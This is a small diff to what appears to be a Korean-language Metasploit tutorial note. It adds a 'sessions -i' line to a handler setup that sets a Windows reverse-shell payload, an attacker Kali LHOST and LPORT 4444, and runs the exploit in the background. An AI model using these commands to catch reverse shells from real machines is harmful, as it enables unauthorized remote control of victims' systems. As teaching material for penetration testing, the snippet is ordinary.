@@ -99,6 +99,7 @@ set payload <생성한 핸들러의 페이로드>    # ex) windows/shell_reverse
 set LHOST <칼리IP>
 set LPORT 4444
 exploit -j    # 백그라운드 실행
+sessions -i <셸 넘버> # 생성된 셸 세션으로 들어가기 
 ```
 
 ---
